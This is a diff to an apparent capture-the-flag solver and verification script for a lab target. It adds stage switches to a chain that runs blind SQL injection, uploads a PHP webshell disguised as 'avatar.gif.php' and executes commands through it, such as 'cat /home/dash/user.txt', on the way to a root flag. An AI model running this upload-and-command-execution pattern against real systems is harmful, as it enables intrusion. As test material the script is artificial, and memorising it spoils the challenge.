@@ -16,6 +16,9 @@ ADMIN = "http://admin.usage.trytopwn.test"
 EXPECTED_DB = os.environ["EXPECTED_DB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
+STAGE = os.environ.get("USAGE_STAGE", "integrated")
+if STAGE not in {"blind", "avatar", "integrated", "listfile"}:
+    raise SystemExit("USAGE_STAGE must be blind, avatar, integrated or listfile")
 session = requests.Session()
 session.trust_env = False
 # Player network must not reach database, X Protocol, PHP-FPM or Monit.
@@ -122,7 +125,9 @@ db_flag = extract_ascii(
 assert db_flag == EXPECTED_DB, ("database Flag mismatch", db_flag)
 assert re.fullmatch(r"TTP\{[a-z2-7]{16}\}", db_flag)
 print("PASS: extracted the exact version-baked Flag from the real admin_users.remember_token field", flush=True)
-
+if STAGE == "blind":
+    print("PASS: Blind Recovery completed from a fresh target instance", flush=True)
+    raise SystemExit(0)
 
 # Time-based blind SQLi is a separate assertion, not inferred from the boolean
 # response test. The true predicate must cause a real MySQL SLEEP() delay.
@@ -211,6 +216,18 @@ assert webshell.status_code == 200 and b"uid=1000(dash)" in webshell.content, (
     webshell.status_code, webshell.content[-800:]
 )
 print("PASS: real Laravel-admin vulnerable Image field upload -> PHP executes as dash", flush=True)
+user_probe = session.get(
+    MAIN + "/uploads/images/avatar.gif.php",
+    params={"cmd": "cat /home/dash/user.txt"},
+    timeout=20,
+)
+assert user_probe.status_code == 200 and EXPECTED_USER.encode() in user_probe.content, (
+    "uploaded PHP foothold did not retrieve the exact User Flag", user_probe.content[-800:]
+)
+print("PASS: uploaded PHP foothold retrieved the exact User Flag as dash", flush=True)
+if STAGE == "avatar":
+    print("PASS: Admin Avatar Upload completed from a fresh target instance", flush=True)
+    raise SystemExit(0)
 
 key_response = session.get(
     MAIN + "/uploads/images/avatar.gif.php",
@@ -279,3 +296,4 @@ try:
 except OSError:
     pass
 print("PASS: complete independent player -> boolean/time SQLi -> admin upload -> dash -> xander -> root Flag chain", flush=True)
+print("PASS: " + STAGE + " Challenge completed from a fresh target instance", flush=True)
